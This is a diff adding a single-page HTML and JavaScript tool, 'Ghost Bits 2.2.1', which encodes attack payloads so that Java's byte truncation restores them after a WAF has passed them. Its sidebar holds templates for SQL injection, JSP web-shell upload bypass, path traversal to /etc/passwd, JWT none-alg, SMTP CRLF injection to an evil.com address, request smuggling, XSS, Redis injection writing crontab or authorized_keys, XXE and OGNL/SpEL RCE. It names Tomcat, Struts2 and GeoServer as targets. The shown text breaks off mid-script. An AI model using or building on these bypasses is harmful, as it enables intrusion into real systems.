@@ -1,0 +1,1049 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Ghost Bits 2.2.1</title>
+<style>
+/* ========== CSS Variables ========== */
+:root {
+  --bg: #191b2a;
+  --card-bg: #21243d;
+  --border: #2d3150;
+  --text: #d0d2e0;
+  --text2: #8889a5;
+  --accent: #b4a5ff;
+  --green: #7ee7a0;
+  --orange: #f5a97f;
+  --red: #f38ba8;
+  --input-bg: #151724;
+  --sidebar-bg: #1e2035;
+  --hover: #272b48;
+  --btn-bg: #7c6dd4;
+  --btn-hover: #9688e8;
+}
+.light {
+  --bg: #FFFAF4;
+  --card-bg: #FFFFFF;
+  --border: #E8D5A3;
+  --text: #3D3522;
+  --text2: #8B7E5C;
+  --accent: #C8960C;
+  --green: #5B8C29;
+  --orange: #D4782F;
+  --red: #C0392B;
+  --input-bg: #FFFDF7;
+  --sidebar-bg: #FFFBF0;
+  --hover: #FFF5D6;
+  --btn-bg: #C8960C;
+  --btn-hover: #D4A520;
+}
+
+/* ========== Layout ========== */
+* { margin:0; padding:0; box-sizing:border-box; }
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'Segoe UI', 'Microsoft YaHei', Consolas, monospace;
+  min-height: 100vh;
+  display: flex;
+  transition: background 0.3s, color 0.3s;
+}
+
+/* ========== Fixed Sidebar ========== */
+.sidebar {
+  position: fixed; left: 0; top: 0; bottom: 0;
+  width: 260px;
+  background: var(--sidebar-bg);
+  border-right: 1px solid var(--border);
+  padding: 16px 12px;
+  overflow-y: auto;
+  z-index: 100;
+  transition: background 0.3s, border 0.3s;
+}
+.sidebar h2 {
+  font-size: 16px; color: var(--accent); margin-bottom: 4px;
+}
+.sidebar .ver {
+  font-size: 11px; color: var(--text2); margin-bottom: 16px;
+}
+.theme-btn {
+  width: 100%; padding: 8px; border: 1px solid var(--border);
+  background: var(--card-bg); color: var(--text);
+  border-radius: 6px; cursor: pointer; font-size: 13px;
+  margin-bottom: 16px; transition: all 0.3s;
+}
+.theme-btn:hover { border-color: var(--accent); }
+
+/* Sidebar injection groups */
+.inj-group {
+  margin-bottom: 8px;
+}
+.inj-title {
+  display: block; width: 100%; text-align: left;
+  padding: 10px 12px; border: none;
+  background: transparent; color: var(--accent);
+  font-size: 13px; font-weight: bold; cursor: pointer;
+  border-radius: 6px; margin-bottom: 2px;
+  transition: background 0.2s;
+}
+.inj-title:hover { background: var(--hover); }
+.inj-title::before {
+  content: '▶ '; font-size: 10px; display: inline-block;
+  transition: transform 0.2s; width: 16px;
+}
+.inj-title.open::before { transform: rotate(90deg); }
+
+.inj-items {
+  display: none; padding-left: 12px; margin-bottom: 8px;
+}
+.inj-items.show { display: block; }
+
+.tpl-btn {
+  display: block; width: 100%; text-align: left;
+  padding: 7px 10px; margin: 2px 0;
+  border: 1px solid transparent; border-radius: 4px;
+  background: var(--card-bg); color: var(--text);
+  font-size: 12px; cursor: pointer;
+  transition: all 0.2s;
+}
+.tpl-btn:hover { border-color: var(--accent); background: var(--hover); }
+.tpl-btn .desc { font-size: 10px; color: var(--text2); display: block; }
+
+/* ========== Main Content ========== */
+.main {
+  margin-left: 260px; flex: 1; padding: 30px 40px;
+  max-width: calc(100vw - 260px);
+}
+h1 { font-size: 24px; color: var(--accent); margin-bottom: 6px; }
+.sub { color: var(--text2); font-size: 13px; margin-bottom: 28px; }
+.sub span { color: var(--orange); }
+
+.card {
+  background: var(--card-bg); border: 1px solid var(--border);
+  border-radius: 8px; padding: 20px; margin-bottom: 16px;
+  transition: background 0.3s, border 0.3s;
+}
+.card label {
+  display: block; font-size: 13px; font-weight: bold;
+  color: var(--text); margin-bottom: 8px;
+}
+textarea {
+  width: 100%; height: 100px;
+  background: var(--input-bg); color: var(--green);
+  border: 1px solid var(--border); border-radius: 6px;
+  padding: 12px; font-family: Consolas, monospace;
+  font-size: 14px; resize: vertical;
+  transition: background 0.3s, border 0.3s, color 0.3s;
+}
+textarea:focus { outline: none; border-color: var(--accent); }
+textarea::placeholder { color: var(--text2); opacity: 0.5; font-style: italic; }
+textarea#output { color: var(--orange); }
+textarea#decoded { color: var(--accent); }
+
+.btns { display: flex; gap: 8px; margin-top: 10px; flex-wrap: wrap; }
+button {
+  padding: 9px 20px; border: none; border-radius: 6px;
+  font-size: 13px; font-weight: bold; cursor: pointer;
+  transition: all 0.2s;
+}
+.btn-primary { background: var(--btn-bg); color: #fff; }
+.btn-primary:hover { background: var(--btn-hover); }
+.btn-copy { background: var(--border); color: var(--text); }
+.btn-copy:hover { background: var(--text2); color: #fff; }
+.btn-danger { background: var(--red); color: #fff; }
+.btn-danger:hover { opacity: 0.85; }
+
+/* ========== Quick Ref Table ========== */
+.keywords-table { width: 100%; border-collapse: collapse; font-size: 12px; }
+.keywords-table th, .keywords-table td {
+  border: 1px solid var(--border); padding: 5px 10px; text-align: center;
+}
+.keywords-table th { background: var(--hover); color: var(--accent); }
+.keywords-table td.code { color: var(--orange); font-size: 13px; }
+
+/* ========== Modal for template variables ========== */
+.modal-overlay {
+  display: none; position: fixed; inset: 0;
+  background: rgba(0,0,0,0.6); z-index: 200;
+  justify-content: center; align-items: center;
+}
+.modal-overlay.show { display: flex; }
+.modal {
+  background: var(--card-bg); border: 1px solid var(--border);
+  border-radius: 10px; padding: 24px; width: 460px;
+  max-height: 80vh; overflow-y: auto;
+}
+.modal h3 { color: var(--accent); margin-bottom: 6px; font-size: 15px; }
+.modal .tpl-sql {
+  font-size: 11px; color: var(--green); background: var(--input-bg);
+  padding: 8px; border-radius: 4px; margin: 8px 0;
+  word-break: break-all;
+}
+.modal input {
+  width: 100%; padding: 8px 10px; margin: 5px 0 12px;
+  background: var(--input-bg); color: var(--text);
+  border: 1px solid var(--border); border-radius: 4px;
+  font-family: Consolas, monospace; font-size: 13px;
+}
+.modal input:focus { outline: none; border-color: var(--accent); }
+.modal .var-label { font-size: 11px; color: var(--text2); display: block; }
+.modal .modal-btns { display: flex; gap: 8px; justify-content: flex-end; }
+
+/* ========== Hex Chip ========== */
+.hex-row { display: flex; flex-wrap: wrap; gap: 4px; margin-top: 8px; }
+.hex-chip {
+  background: var(--hover); border: 1px solid var(--border);
+  border-radius: 4px; padding: 3px 7px; font-size: 11px;
+}
+.hex-chip .u { color: var(--accent); }
+.hex-chip .b { color: var(--orange); }
+.hex-chip .a { color: var(--green); }
+
+/* ========== Summary Table ========== */
+.summary-table { width: 100%; border-collapse: collapse; font-size: 11px; margin-top: 10px; }
+.summary-table th, .summary-table td {
+  border: 1px solid var(--border); padding: 6px 8px; text-align: left;
+}
+.summary-table th { background: var(--hover); color: var(--accent); font-size: 12px; }
+.summary-table td:nth-child(1) { font-weight: bold; white-space: nowrap; }
+.summary-table td:nth-child(3) { font-family: Consolas, monospace; font-size: 10px; }
+.summary-table td:nth-child(4) { font-size: 10px; color: var(--text2); }
+.summary-table tr:hover { background: var(--hover); }
+
+/* ========== Mobile Toggle Button (Sidebar) ========== */
+.mobile-toggle {
+  width: 100%; padding: 8px; margin-top: 8px;
+  border: 2px dashed var(--accent); border-radius: 8px;
+  background: transparent; color: var(--accent);
+  font-size: 13px; font-weight: bold; cursor: pointer;
+  transition: all 0.3s;
+}
+.mobile-toggle:hover { background: rgba(180,165,255,0.1); }
+.mobile-toggle.active { background: var(--accent); color: #fff; border-style: solid; }
+
+/* ========== Mobile Top Bar ========== */
+.mobile-topbar {
+  display: none; position: fixed; top: 0; left: 0; right: 0; z-index: 150;
+  height: 48px; background: var(--sidebar-bg); border-bottom: 1px solid var(--border);
+  align-items: center; padding: 0 12px; gap: 8px;
+}
+.mobile-topbar button {
+  padding: 6px 12px; border: 1px solid var(--border);
+  border-radius: 6px; background: var(--card-bg); color: var(--text);
+  font-size: 13px; cursor: pointer; white-space: nowrap;
+}
+.mobile-topbar button.accent { background: var(--accent); color: #fff; border-color: var(--accent); }
+
+/* ========== Sidebar Overlay (mobile drawer) ========== */
+.sidebar-overlay {
+  display: none; position: fixed; inset: 0; z-index: 200;
+  background: rgba(0,0,0,0.5);
+}
+.sidebar-overlay.show { display: block; }
+
+/* ========== Mobile / 移动端模式 ========== */
+body.mobile .sidebar {
+  position: fixed; left: 0; top: 0; bottom: 0; z-index: 250;
+  transform: translateX(-100%); transition: transform 0.3s ease;
+  display: block !important;
+}
+body.mobile .sidebar.open { transform: translateX(0); }
+body.mobile .main { margin-left: 0; padding: 56px 14px 20px; max-width: 100%; }
+body.mobile .card-ref { display: none; }
+body.mobile .card-summary { display: none; }
+body.mobile .sub { display: none; }
+body.mobile .banner { display: none; }
+body.mobile h1 { font-size: 18px; }
+body.mobile textarea { height: 80px; font-size: 13px; }
+body.mobile .card { padding: 12px; margin-bottom: 10px; }
+body.mobile .btns { gap: 5px; flex-wrap: wrap; }
+body.mobile button { padding: 6px 12px; font-size: 12px; }
+body.mobile .mobile-topbar { display: flex; }
+body.mobile .mobile-toggle { display: none; }
+body.mobile .sidebar-close { display: block !important; }
+
+/* ========== Auto-responsive (small screens) ========== */
+@media (max-width: 768px) {
+  body:not(.desktop-force) .sidebar {
+    position: fixed; left: 0; top: 0; bottom: 0; z-index: 250;
+    transform: translateX(-100%); transition: transform 0.3s ease;
+    display: block !important;
+  }
+  body:not(.desktop-force) .sidebar.open { transform: translateX(0); }
+  body:not(.desktop-force) .main { margin-left: 0; padding: 56px 14px 20px; max-width: 100%; }
+  body:not(.desktop-force) .card-ref { display: none; }
+  body:not(.desktop-force) .card-summary { display: none; }
+  body:not(.desktop-force) .sub { display: none; }
+  body:not(.desktop-force) .banner { display: none; }
+  body:not(.desktop-force) textarea { height: 80px; }
+  body:not(.desktop-force) h1 { font-size: 18px; }
+  body:not(.desktop-force) .card { padding: 12px; }
+  body:not(.desktop-force) button { padding: 6px 12px; font-size: 12px; }
+  body:not(.desktop-force) .mobile-topbar { display: flex; }
+  .mobile-toggle { display: none; }
+  .sidebar-close { display: block !important; }
+}
+</style>
+</head>
+<body>
+
+<!-- ============ FIXED SIDEBAR ============ -->
+<div class="sidebar">
+  <div class="sidebar-close" onclick="closeSidebar()" style="display:none;text-align:right;padding:4px 8px;font-size:20px;cursor:pointer;color:var(--text2);">✕</div>
+  <h2>👻 Ghost Bits 2.2.1</h2>
+  <div class="ver">⚠️ 仅适用于Java后端 · 12种攻击模版</div>
+  <button class="theme-btn" onclick="toggleTheme()" id="themeBtn">☀️ Light Mode</button>
+
+  <!-- 联合查询 -->
+  <div class="inj-group">
+    <button class="inj-title open" onclick="toggleGroup(this)">UNION Query</button>
+    <div class="inj-items show">
+      <button class="tpl-btn" onclick="useTpl('orderby')">ORDER BY Columns<span class="desc">' ORDER BY n--</span></button>
+      <button class="tpl-btn" onclick="useTpl('union')">UNION SELECT<span class="desc">' UNION SELECT ...--</span></button>
+      <button class="tpl-btn" onclick="useTpl('database')">Database Name<span class="desc">database() / SCHEMA()</span></button>
+      <button class="tpl-btn" onclick="useTpl('tables')">Table Names<span class="desc">information_schema.tables</span></button>
+      <button class="tpl-btn" onclick="useTpl('columns')">Column Names<span class="desc">information_schema.columns</span></button>
+      <button class="tpl-btn" onclick="useTpl('dump')">Dump Data<span class="desc">concat / group_concat</span></button>
+    </div>
+  </div>
+
+  <!-- 报错注入 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Error-Based</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('updatexml')">UpdateXML<span class="desc">updatexml(1,concat(0x7e,..),1)</span></button>
+      <button class="tpl-btn" onclick="useTpl('extractvalue')">ExtractValue<span class="desc">extractvalue(1,concat(..))</span></button>
+      <button class="tpl-btn" onclick="useTpl('floor')">Floor Rand<span class="desc">floor(rand(0)*2) 报错</span></button>
+      <button class="tpl-btn" onclick="useTpl('exp')">Double Query<span class="desc">exp(~(query)) 溢出报错</span></button>
+    </div>
+  </div>
+
+  <!-- 布尔盲注 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Boolean Blind</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('bool-len')">测长度<span class="desc">AND length(database())=n</span></button>
+      <button class="tpl-btn" onclick="useTpl('bool-substr')">逐字爆破<span class="desc">AND substr((q),p,1)='c'</span></button>
+      <button class="tpl-btn" onclick="useTpl('bool-ascii')">ASCII二分法<span class="desc">AND ascii(substr((q),p,1))>n</span></button>
+      <button class="tpl-btn" onclick="useTpl('bool-ord')">ORD爆破<span class="desc">AND ord(substr((q),p,1))=n</span></button>
+    </div>
+  </div>
+
+  <!-- 时间盲注 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Time-Based</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('time-sleep')">Sleep延时<span class="desc">AND sleep(n)--</span></button>
+      <button class="tpl-btn" onclick="useTpl('time-bench')">Benchmark<span class="desc">AND benchmark(N,expr)</span></button>
+      <button class="tpl-btn" onclick="useTpl('time-if')">IF条件延时<span class="desc">AND if(condition,sleep(n),0)</span></button>
+      <button class="tpl-btn" onclick="useTpl('time-heavy')">重查询延时<span class="desc">AND (SELECT count(*) FROM ... a,b)</span></button>
+    </div>
+  </div>
+
+  <div style="margin-top:8px; border-top:1px solid var(--border);"></div>
+
+  <!-- 文件上传绕过 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">File Upload</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('fu-ext')">Extension Bypass<span class="desc">shell.jsp;.txt / .Jsp / %00截断</span></button>
+      <button class="tpl-btn" onclick="useTpl('fu-content')">Content-Type Spoof<span class="desc">image/jpeg + 图片马</span></button>
+      <button class="tpl-btn" onclick="useTpl('fu-ghost')">Ghost Bits Extension<span class="desc">.jsp → ŬŴŰ →截断还原</span></button>
+    </div>
+  </div>
+
+  <!-- 路径穿越 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Path Traversal</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('pt-linux')">Linux Sensitive Files<span class="desc">../../etc/passwd → ĮĮįetc/passwd</span></button>
+      <button class="tpl-btn" onclick="useTpl('pt-webinf')">Java WEB-INF<span class="desc">WEB-INF/web.xml / application.properties</span></button>
+      <button class="tpl-btn" onclick="useTpl('pt-windows')">Windows System Files<span class="desc">windows/win.ini / hosts</span></button>
+      <button class="tpl-btn" onclick="useTpl('pt-ghost')">Ghost Bits ../<span class="desc">ĮĮį = U+012E,012E,012F</span></button>
+    </div>
+  </div>
+
+  <!-- 认证绕过 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Auth Bypass</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('ab-sqli')">SQLi Login<span class="desc">' OR 1=1-- / admin'--</span></button>
+      <button class="tpl-btn" onclick="useTpl('ab-jwt')">JWT None Alg<span class="desc">alg:none + 空签名绕过</span></button>
+      <button class="tpl-btn" onclick="useTpl('ab-cookie')">Cookie/Header Forgery<span class="desc">X-Forwarded-For / role=admin</span></button>
+      <button class="tpl-btn" onclick="useTpl('ab-ghost')">Ghost Bits WAF Bypass<span class="desc">' ŌŒ 1=1-- 绕过登录WAF</span></button>
+    </div>
+  </div>
+
+  <!-- SMTP注入 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">SMTP Injection</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('smtp-crlf')">CRLF Header Injection<span class="desc">%0d%0aCc:attacker@evil.com</span></button>
+      <button class="tpl-btn" onclick="useTpl('smtp-ghost')">Ghost Bits CRLF<span class="desc">\r\n → ÝŠ (U+010D,U+010A)</span></button>
+      <button class="tpl-btn" onclick="useTpl('smtp-body')">Email Body Injection<span class="desc">MIME分段 + HTML/XSS payload</span></button>
+    </div>
+  </div>
+
+  <!-- 请求走私 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Request Smuggling</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('rs-clte')">CL.TE Smuggling<span class="desc">Content-Length + Transfer-Encoding冲突</span></button>
+      <button class="tpl-btn" onclick="useTpl('rs-tecl')">TE.CL Smuggling<span class="desc">前端TE后端CL → 队列投毒</span></button>
+      <button class="tpl-btn" onclick="useTpl('rs-ghost')">Ghost Bits CRLF Smuggling<span class="desc">ÝŠ编码绕过WAF走私检测</span></button>
+    </div>
+  </div>
+
+  <!-- XSS -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">XSS</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('xss-reflect')">Reflected XSS<span class="desc">img/onerror 绕过Java XSS过滤器</span></button>
+      <button class="tpl-btn" onclick="useTpl('xss-event')">HTML Entity Bypass<span class="desc">&#x6f;nerror → onerror</span></button>
+      <button class="tpl-btn" onclick="useTpl('xss-ghost')">Ghost Bits XSS<span class="desc">ŴŨŲŪŰŵ→script 绕过Java XSS过滤器</span></button>
+    </div>
+  </div>
+
+  <!-- Redis/XML污染 -->
+  <div class="inj-group">
+    <button class="inj-title" onclick="toggleGroup(this)">Redis/XML Injection</button>
+    <div class="inj-items">
+      <button class="tpl-btn" onclick="useTpl('redis-resp')">Redis RESP Injection<span class="desc">CRLF注入RESP协议 → 写crontab/authorized_keys</span></button>
+      <button class="tpl-btn" onclick="useTpl('xxe-basic')">XXE External Entity<span class="desc">&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;</span></button>
+      <button class="tpl-btn" onclick="useTpl('xml-ghost')">Ghost Bits XML Bypass<span class="desc">编码XXE payload绕过XML Gateway</span></button>
+    </div>
+  </div>
+
+  <button class="mobile-toggle" id="mobileBtn" onclick="toggleMobile()">Mobile Mode</button>
+
+  <div style="margin-top:12px; border-top:1px solid var(--border); padding-top:12px;">
+    <button class="tpl-btn" style="color:var(--red);" onclick="clearAll()">Clear All</button>
+  </div>
+</div>
+
+<!-- ============ MAIN CONTENT ============ -->
+<div class="main">
+  <h1>👻 Ghost Bits 2.2.1</h1>
+  <div style="color:var(--text2);font-size:13px;margin-bottom:18px;">Lightweight Cross-Platform Transcoder</div>
+  <div class="sub">Java (byte)ch truncation bypass · <span>WAF sees Unicode → Java restores ASCII → Ghost execution</span></div>
+
+  <!-- ====== 移动端顶栏 ====== -->
+  <div class="mobile-topbar" id="mobileTopbar">
+    <button onclick="openSidebar()">Templates</button>
+    <button class="accent" onclick="toggleMobile()" style="flex:1;text-align:center;">Desktop</button>
+    <button id="mobileThemeBtn" onclick="mobileToggleTheme()">☀️</button>
+  </div>
+
+  <!-- 侧栏遮罩 -->
+  <div class="sidebar-overlay" id="sidebarOverlay" onclick="closeSidebar()"></div>
+
+  <div class="banner" style="background:rgba(180,165,255,0.08);border:1px solid var(--accent);border-radius:6px;padding:10px 16px;margin-bottom:20px;font-size:12px;color:var(--accent);">
+    ⚠️ <b>Ghost Bits encoding applies to Java backends only</b> — Relies on <code>char→(byte)ch</code> low-byte truncation. NOT applicable to PHP/.NET/Python. Targets: Tomcat/Jetty/Undertow/Spring/Struts2/GeoServer/Openfire etc.
+  </div>
+
+  <!-- Input -->
+  <div class="card">
+    <label>Input Payload</label>
+    <textarea id="input" placeholder="Enter payload here, e.g.: ' UNION SELECT database(),NULL,NULL--"></textarea>
+    <div class="btns">
+      <button class="btn-primary" onclick="gbEncode()">Ghost Encode</button>
+      <button class="btn-copy" onclick="copyText('output')">Copy Result</button>
+      <button class="btn-copy" onclick="copyAsURL()">Copy as URL</button>
+      <button class="btn-danger" onclick="clearAll()">Clear</button>
+    </div>
+  </div>
+
+  <!-- Output -->
+  <div class="card">
+    <label>Ghost Bits Encoded Output</label>
+    <textarea id="output" readonly placeholder="Result will appear here..."></textarea>
+    <div class="btns">
+      <button class="btn-primary" onclick="gbDecode()">Decode Verify</button>
+      <button class="btn-copy" onclick="copyText('decoded')">Copy Decoded</button>
+    </div>
+  </div>
+
+  <!-- Decode -->
+  <div class="card" id="decodeCard" style="display:none;">
+    <label>Java (byte)ch Truncation Result</label>
+    <textarea id="decoded" readonly></textarea>
+    <div class="hex-row" id="hexPreview"></div>
+  </div>
+
+  <!-- Quick Reference -->
+  <div class="card card-ref">
+    <label>Keyword Reference</label>
+    <table class="keywords-table">
+      <tr><th>关键字</th><th>Ghost Bits编码</th><th>Unicode码点</th></tr>
+      <tr><td>AND</td><td class="code" id="r-AND">-</td><td>U+0141,U+014E,U+0144</td></tr>
+      <tr><td>OR</td><td class="code" id="r-OR">-</td><td>U+014C,U+0155</td></tr>
+      <tr><td>UNION</td><td class="code" id="r-UNION">-</td><td>U+0155,U+014E,U+0149,U+014F,U+014E</td></tr>
+      <tr><td>SELECT</td><td class="code" id="r-SELECT">-</td><td>U+0153,U+0145,U+014C,U+0145,U+0143,U+0154</td></tr>
+      <tr><td>FROM</td><td class="code" id="r-FROM">-</td><td>U+0146,U+0152,U+014F,U+014D</td></tr>
+      <tr><td>WHERE</td><td class="code" id="r-WHERE">-</td><td>U+0157,U+0148,U+0145,U+0152,U+0145</td></tr>
+      <tr><td>NULL</td><td class="code" id="r-NULL">-</td><td>U+014E,U+0155,U+014C,U+014C</td></tr>
+      <tr><td>../</td><td class="code" id="r-../">-</td><td>U+012E,U+012E,U+012F</td></tr>
+      <tr><td>SLEEP</td><td class="code" id="r-SLEEP">-</td><td>U+0153,U+014C,U+0145,U+0145,U+0150</td></tr>
+      <tr><td>database</td><td class="code" id="r-database">-</td><td>U+0144,U+0141,U+0154,U+0141,U+0142,U+0141,U+0153,U+0145</td></tr>
+      <tr><td>CRLF(\r\n)</td><td class="code" id="r-CRLF">-</td><td>U+010D(\r) U+010A(\n) → ÝŠ</td></tr>
+      <tr><td>DOCTYPE</td><td class="code" id="r-DOCTYPE">-</td><td>XXE绕过 — Ghost Bits编码XML关键字</td></tr>
+      <tr><td>ENTITY</td><td class="code" id="r-ENTITY">-</td><td>XXE — ŅŎŔŉŔŹ →截断→ ENTITY</td></tr>
+      <tr><td>OGNL/SpEL</td><td class="code" id="r-OGNL">-</td><td>表达式注入RCE — Ghost Bits绕过</td></tr>
+    </table>
+  </div>
+
+  <!-- Attack Principles Summary -->
+  <div class="card card-summary">
+    <label>Attack Vector Overview — Java Backend Only (char→byte Truncation)</label>
+    <table class="summary-table">
+      <tr><th>Attack Type</th><th>Principle</th><th>Ghost Bits Encoding</th><th>Applicable Java Components</th></tr>
+      <tr>
+        <td>🔗 SQL注入</td>
+        <td>SQL keywords blocked by WAF</td>
+        <td>AND→ŅŎń, UNION→ŕŎŉŏŎ, SELECT→œŅŌŅŃŔ</td>
+        <td>🏗 Tomcat/SpringBoot/Struts2 (JDBC连接MySQL/Oracle/MSSQL/PG)</td>
+      </tr>
+      <tr>
+        <td>📁 文件上传</td>
+        <td>Extension whitelist bypass, WAF blocks .jsp</td>
+        <td>.jsp→ŮŬŴŰ<br>shell.ŬŴŰ → (byte)ch截断→shell.jsp</td>
+        <td>🏗 Tomcat/Jetty/Undertow 文件上传接口 (Servlet/Spring MVC)</td>
+      </tr>
+      <tr>
+        <td>Path Traversal</td>
+        <td>../ blocked by WAF/Filter</td>
+        <td>../→ĮĮį (U+012E,012E,012F)<br>../../etc/passwd→ĮĮįĮĮįetc/passwd</td>
+        <td>🏗 若依/Spring/Confluence/Openfire — Java文件下载/读取接口</td>
+      </tr>
+      <tr>
+        <td>Auth Bypass</td>
+        <td>Login SQLi blocked by WAF</td>
+        <td>' ŌŒ 1=1-- →绕过WAF<br>admin'-- → ŪŤŭũŮ'--</td>
+        <td>🏗 Spring Security/Shiro/CAS — Java登录入口 + 数据库认证</td>
+      </tr>
+      <tr>
+        <td>📧 SMTP注入</td>
+        <td>CRLF blocked by Java input filter</td>
+        <td>\r→Ý(U+010D), \n→Š(U+010A)<br>ÝŠCc: evil@host.com</td>
+        <td>🏗 Angus Mail(com.sun.mail) / Spring Mail — Java邮件发送接口</td>
+      </tr>
+      <tr>
+        <td>Request Smuggling</td>
+        <td>CRLF in HTTP headers blocked by WAF</td>
+        <td>Transfer-Encoding头注入ÝŠ<br>Content-Length混淆绕过</td>
+        <td>🏗 Tomcat/Jetty/Undertow + 前端代理(Nginx/HAProxy)</td>
+      </tr>
+      <tr>
+        <td>💉 XSS</td>
+        <td><script> blocked by XSS filter</td>
+        <td>script→ŴŨŲŪŰŵ, onerror→ŰŮŅŲŲŰŲ<br>&lt;ŴŨŲŪŰŵ&gt;→截断→&lt;script&gt;</td>
+        <td>🏗 Java ESAPI/XSS Filter / Spring HtmlUtils + WAF</td>
+      </tr>
+      <tr>
+        <td>🗄 Redis注入</td>
+        <td>CRLF/RESP blocked by input filter</td>
+        <td>RESP序列: *1ÝŠ$8ÝŠflushallÝŠ<br>→截断还原→执行Redis命令</td>
+        <td>🏗 SSRF→Redis (通过Java HTTP客户端如HttpClient/OkHttp)</td>
+      </tr>
+      <tr>
+        <td>📄 XML/XXE</td>
+        <td>ENTITY/DOCTYPE blocked by XML Gateway</td>
+        <td>ENTITY→ŅŎŔŉŔŹ, SYSTEM→œřœŔŅŌ<br>XXE payload编码绕过</td>
+        <td>🏗 Java XML解析器 (SAX/DOM/StAX/JAXB) + WAF/XML Gateway</td>
+      </tr>
+      <tr>
+        <td>💥 表达式RCE</td>
+        <td>OGNL/SpEL/MVEL/JXPath blocked by WAF</td>
+        <td>exec(ŲŵŮŴũŭŅ.ŧŅŴŒŵŮŴũŭŅ.ŧ...</td>
+        <td>🏗 GeoServer(JXPath) / Struts2(OGNL) / Spring(SpEL) / Openfire</td>
+      </tr>
+    </table>
+  </div>
+
+  <div style="text-align:left;padding:24px 0 12px;font-style:italic;font-size:12px;color:var(--text2);letter-spacing:1px;">&nbsp;&nbsp;Author: Azursnow</div>
+  <div style="text-align:left;padding:0 0 20px;font-size:11px;color:var(--text2);">(BUG反馈及优化建议:1209643194@qq.com)</div>
+
+</div>
+
+<!-- ============ MODAL for template variables ============ -->
+<div class="modal-overlay" id="modalOverlay" onclick="closeModal(event)">
+  <div class="modal" onclick="event.stopPropagation()">
+    <h3 id="modalTitle">Template Config</h3>
+    <div class="tpl-sql" id="modalTpl"></div>
+    <div id="modalVars"></div>
+    <div class="modal-btns">
+      <button class="btn-copy" onclick="closeModal()">Cancel</button>
+      <button class="btn-primary" onclick="applyTpl()">Generate</button>
+    </div>
+  </div>
+</div>
+
+<!-- ============ JAVASCRIPT ============ -->
+<script>
+// ======== Ghost Bits Core ========
+const KEYWORDS = ['AND','OR','UNION','SELECT','FROM','WHERE','NULL','../','SLEEP','database','INFORMATION_SCHEMA','TABLES','COLUMNS','LIKE','ORDER','BY','GROUP_CONCAT','CONCAT','SUBSTR','ASCII','LENGTH','IF','BENCHMARK','UPDATE','INSERT','DELETE','DROP','EXEC','HAVING','COUNT','PASSWD','WEB-INF','XXE','DOCTYPE','ENTITY','SYSTEM','SSRF','RCE','OGNL','RESP','CRLF'];
+
+function ghostEncode(str) {
+  var r = '';
+  for (var i = 0; i < str.length; i++) {
+    var code = str.charCodeAt(i);
+    if (code < 128) {
+      for (var base = 0x0100; base <= 0x017F; base++) {
+        if ((base & 0xFF) === code) {
+          r += String.fromCharCode(base);
+          break;
+        }
+      }
+    } else { r += str[i]; }
+  }
+  return r;
+}
+
+function ghostDecode(str) {
+  var r = '';
+  for (var i = 0; i < str.length; i++) {
+    r += String.fromCharCode(str.charCodeAt(i) & 0xFF);
+  }
+  return r;
+}
+
+// ======== Main Actions ========
+function gbEncode() {
+  var input = document.getElementById('input').value;
+  if (!input) { shake('input'); return; }
+  var result = ghostEncode(input);
+  document.getElementById('output').value = result;
+  document.getElementById('decodeCard').style.display = 'block';
+  document.getElementById('decoded').value = ghostDecode(result);
+  refreshRefs();
+  showHex(result);
+}
+
+function gbDecode() {
+  var input = document.getElementById('output').value;
+  if (!input) { shake('output'); return; }
+  var result = ghostDecode(input);
+  document.getElementById('decoded').value = result;
+  document.getElementById('decodeCard').style.display = 'block';
+  showHex(input);
+}
+
+function showHex(str) {
+  var hex = '';
+  for (var i = 0; i < str.length; i++) {
+    var c = str[i], code = c.charCodeAt(0), low = code & 0xFF, ascii = String.fromCharCode(low);
+    if (code > 127) {
+      hex += '<span class="hex-chip"><span class="u">U+'+code.toString(16).toUpperCase().padStart(4,'0')+'</span>→<span class="b">0x'+low.toString(16).toUpperCase().padStart(2,'0')+'</span>=<span class="a">'+ascii+'</span></span> ';
+    }
+  }
+  document.getElementById('hexPreview').innerHTML = hex || '(纯ASCII，无需截断)';
+}
+
+function refreshRefs() {
+  KEYWORDS.forEach(function(k) {
+    var el = document.getElementById('r-'+k.replace('/',''));
+    if (el) el.textContent = ghostEncode(k);
+  });
+}
+
+function copyText(id) {
+  var el = document.getElementById(id);
+  el.select(); el.setSelectionRange(0, 99999);
+  navigator.clipboard.writeText(el.value).then(function(){
+    flash(id);
+  }).catch(function(){
+    document.execCommand('copy');
+  });
+}
+
+function copyAsURL() {
+  var text = document.getElementById('output').value;
+  var encoded = encodeURIComponent(text);
+  navigator.clipboard.writeText(encoded).catch(function(){
+    var el = document.createElement('textarea');
+    el.value = encoded; document.body.appendChild(el);
+    el.select(); document.execCommand('copy'); document.body.removeChild(el);
+  });
+  flash('output');
+}
+
+function clearAll() {
+  document.getElementById('input').value = '';
+  document.getElementById('output').value = '';
+  document.getElementById('decoded').value = '';
+  document.getElementById('decodeCard').style.display = 'none';
+}
+
+// ======== Theme ========
+function openSidebar() {
+  document.querySelector('.sidebar').classList.add('open');
+  document.getElementById('sidebarOverlay').classList.add('show');
+}
+function closeSidebar() {
+  document.querySelector('.sidebar').classList.remove('open');
